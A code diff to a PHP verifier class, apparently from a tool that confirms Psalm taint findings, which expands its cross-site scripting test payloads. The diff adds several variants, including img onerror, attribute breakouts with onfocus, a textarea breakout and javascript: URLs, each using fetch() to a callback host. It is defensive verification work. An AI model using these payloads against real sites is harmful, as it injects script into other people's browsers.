@@ -1321,8 +1321,33 @@ final class Verifier
         string $callbackBaseUrl,
         string $nonce,
     ): array {
-        [$attack, $control] = self::xssPayloads($issueType, $key, $callbackBaseUrl, $nonce);
-        return [['attack' => $attack, 'replay' => null, 'control' => $control]];
+        $callback = $callbackBaseUrl . '/xss-' . $nonce;
+        $javascript = "fetch('" . $callback . "')";
+        $element = '<img src=x onerror="' . $javascript . '">';
+        $payloads = match ($issueType) {
+            'TaintedHtmlAttribute' => [
+                'x onerror=' . $javascript,
+                'x" autofocus onfocus="' . $javascript . '" x="',
+                "x' autofocus onfocus='" . $javascript . "' x='",
+            ],
+            'TaintedUrlScheme' => ['javascript:' . $javascript],
+            default => [
+                $element,
+                '">' . $element,
+                "'>" . $element,
+                '</textarea>' . $element,
+            ],
+        };
+        $control = $issueType === 'TaintedUrlScheme' ? '/psalm-online-safe' : 'psalm-online-safe';
+
+        return array_map(
+            static fn(string $payload): array => [
+                'attack' => [$key => $payload],
+                'replay' => null,
+                'control' => [$key => $control],
+            ],
+            $payloads,
+        );
     }
 
     /**
@@ -1405,28 +1430,6 @@ final class Verifier
             ],
             $pairs,
         );
-    }
-
-    /**
-     * @return array{array<string, string>, array<string, string>}
-     * @psalm-pure
-     */
-    private static function xssPayloads(
-        string $issueType,
-        string $key,
-        string $callbackBaseUrl,
-        string $nonce,
-    ): array {
-        $callback = $callbackBaseUrl . '/xss-' . $nonce;
-        $javascript = "fetch('" . $callback . "')";
-        $payload = match ($issueType) {
-            'TaintedHtmlAttribute' => 'x onerror=' . $javascript,
-            'TaintedUrlScheme' => 'javascript:' . $javascript,
-            default => '<img src=x onerror="' . $javascript . '">',
-        };
-        $control = $issueType === 'TaintedUrlScheme' ? '/psalm-online-safe' : 'psalm-online-safe';
-
-        return [[$key => $payload], [$key => $control]];
     }
 
     /** @psalm-pure */
